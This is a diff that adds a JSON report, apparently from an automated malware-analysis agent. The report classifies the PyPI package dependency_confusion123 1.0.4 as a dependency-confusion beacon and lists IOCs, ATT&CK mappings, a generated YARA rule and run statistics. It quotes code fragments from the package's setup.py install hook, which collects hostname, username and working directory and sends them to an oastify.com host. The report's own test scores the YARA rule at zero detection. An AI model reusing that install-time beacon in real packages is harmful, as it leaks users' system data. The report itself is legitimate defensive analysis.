@@ -1,0 +1,159 @@
+{
+  "package": {
+    "name": "dependency_confusion123",
+    "version": "1.0.4",
+    "sha256": "72ccc5341ef72dfcd80170e534f3fedf279ac584a6baeef6a5546db4c486a330",
+    "files_count": 9
+  },
+  "verdict": {
+    "label": "malicious",
+    "confidence": "high"
+  },
+  "family": {
+    "name": "",
+    "behavior_type": "dependency_confusion_beacon",
+    "confidence": "medium",
+    "sources": []
+  },
+  "behaviors": [
+    {
+      "description": "Thông tin máy (hostname, user, IP) chảy vào lời gọi mạng - dấu hiệu beacon dependency confusion",
+      "evidence": {
+        "tool": "semgrep_scan",
+        "file": "setup.py",
+        "line": 15,
+        "snippet": "requests.get(\"https://u3ynvyf8desx9vy4a91eslj4rvxmld92.oastify.com\",params = ploads)"
+      },
+      "evidence_ids": [
+        "E8",
+        "E9"
+      ]
+    }
+  ],
+  "iocs": [
+    {
+      "type": "url",
+      "value": "https://u3ynvyf8desx9vy4a91eslj4rvxmld92.oastify.com",
+      "evidence": {
+        "tool": "read_metadata",
+        "file": "setup.py",
+        "line": 15
+      },
+      "added_by": "agent"
+    },
+    {
+      "type": "domain",
+      "value": "u3ynvyf8desx9vy4a91eslj4rvxmld92.oastify.com",
+      "evidence": {
+        "tool": "read_metadata",
+        "file": "setup.py",
+        "line": 15
+      },
+      "added_by": "agent"
+    }
+  ],
+  "attack": [
+    {
+      "id": "T1195.002",
+      "name": "Supply Chain Compromise: Compromise Software Supply Chain",
+      "evidence": "read_metadata: setup.py cmdclass CustomInstall (dòng 8) chạy mã khi cài gói PyPI dependency_confusion123==1.0.4",
+      "added_by": "agent"
+    },
+    {
+      "id": "T1082",
+      "name": "System Information Discovery",
+      "evidence": "semgrep_scan: rule cmp198-host-info-exfil tại setup.py:15",
+      "added_by": "agent"
+    },
+    {
+      "id": "T1041",
+      "name": "Exfiltration Over C2 Channel",
+      "evidence": "semgrep_scan: rule cmp198-host-info-exfil tại setup.py:15",
+      "added_by": "agent"
+    },
+    {
+      "id": "T1059.006",
+      "name": "Command and Scripting Interpreter: Python",
+      "evidence": "static_facts: rule T1059.006 tại setup.py:9",
+      "added_by": "agent"
+    }
+  ],
+  "yara_rule": "rule CMP198_PyPI_dependency_confusion_beacon\n{\n    meta:\n        description = \"Sinh tu dong tu bao cao agent CMP198 (IOC va ma co bang chung)\"\n        author = \"agent\"\n        date = \"2026-12-30\"\n        hash = \"72ccc5341ef72dfcd80170e534f3fedf279ac584a6baeef6a5546db4c486a330\"\n        package = \"dependency_confusion123==1.0.4\"\n        behavior = \"dependency_confusion_beacon\"\n    strings:\n        $ioc0 = \"u3ynvyf8desx9vy4a91eslj4rvxmld92.oastify.com\" ascii wide nocase\n        $ioc0_b64 = \"u3ynvyf8desx9vy4a91eslj4rvxmld92.oastify.com\" base64\n        $near0 = \"requests.get(\\\"https://u3ynvyf8desx9vy4a91eslj4rvxmld92.oastify.c\" ascii\n        $near1 = \"ploads = {'hostname':hostname,'cwd':cwd,'username':username}\" ascii\n        $near2 = \"username = getpass.getuser()\" ascii\n        $near3 = \"cwd = os.getcwd()\" ascii\n        $near4 = \"setup(name='dependency_confusion123',\" ascii\n        $near5 = \"hostname=socket.gethostname()\" ascii\n        $near6 = \"version='1.0.4',\" ascii\n        $near7 = \"install.run(self)\" ascii\n        $near8 = \"description=\\\"This package is a proof of concept used by author t\" ascii\n        $near9 = \"license='MIT',\" ascii\n        $near10 = \"zip_safe=False,\" ascii\n    condition:\n        filesize < 2MB and (any of ($ioc*) or 8 of ($near*))\n}\n",
+  "yara_test": {
+    "tpr": 0.0,
+    "fpr": 0.0
+  },
+  "unknowns": [],
+  "stats": {
+    "steps": 3,
+    "tool_calls": 5,
+    "tool_errors": 0,
+    "format_errors": 0,
+    "final_retries": 0,
+    "unavailable_calls": 0,
+    "context_trims": 0,
+    "tools_unavailable": [],
+    "verdict_missing": false,
+    "unsupported_claims": 0,
+    "tokens": 10152,
+    "seconds": 17.56,
+    "ram_peak_mb": 420.2,
+    "ram_agent_peak_mb": 89.8,
+    "ram_source": "psutil",
+    "llm_ram_mb": 0.0,
+    "llm_vram_mb": 4541.3,
+    "attack_added": 4,
+    "read_file_capped": 0,
+    "yara_capped": 0,
+    "scan_nudges": 0,
+    "duplicate_calls": 0,
+    "final_revisions": 0,
+    "early_stop": false,
+    "forced_final": true,
+    "llm_errors": 0,
+    "degenerate_replies": 0,
+    "triage_level": "high",
+    "triage_escalations": 0,
+    "triage_blocked": 0,
+    "early_decision": "triage high + rule Semgrep ERROR cmp198-host-info-exfil (dependency_confusion_beacon)",
+    "verify_targets": 1,
+    "verify": "scanner",
+    "model_verdict": "malicious",
+    "floor_reasons": [
+      "rule_manh",
+      "hanh_vi_tinh"
+    ],
+    "post_tools": [
+      "fuzzy_similarity"
+    ],
+    "evidence_items": 17,
+    "yara_post": {
+      "status": "ok",
+      "tuned_on": "tune",
+      "tries": 2,
+      "levels": [
+        1,
+        2
+      ],
+      "level": 1,
+      "tune": {
+        "tpr": 0.0,
+        "fpr": 0.0
+      },
+      "tpr": 0.0,
+      "fpr": 0.0,
+      "tpr_other": 0.0,
+      "other_total": 4,
+      "family_filter": "dependency_confusion_beacon",
+      "meets_target": false,
+      "ioc_only": {
+        "tpr": 0.0,
+        "fpr": 0.0,
+        "tpr_other": 0.0
+      },
+      "ms": 715
+    },
+    "package_subdir": "2024-05-09-dependency-confusion123-v1.0.4/dependency_confusion123-1.0.4"
+  },
+  "log_file": "/home/kali/kq-chinhthuc/20261230_231702_200x3/logs/20261230_232232_241269_2024-05-09-dependency-confusion123-v1.0.4.jsonl"
+}
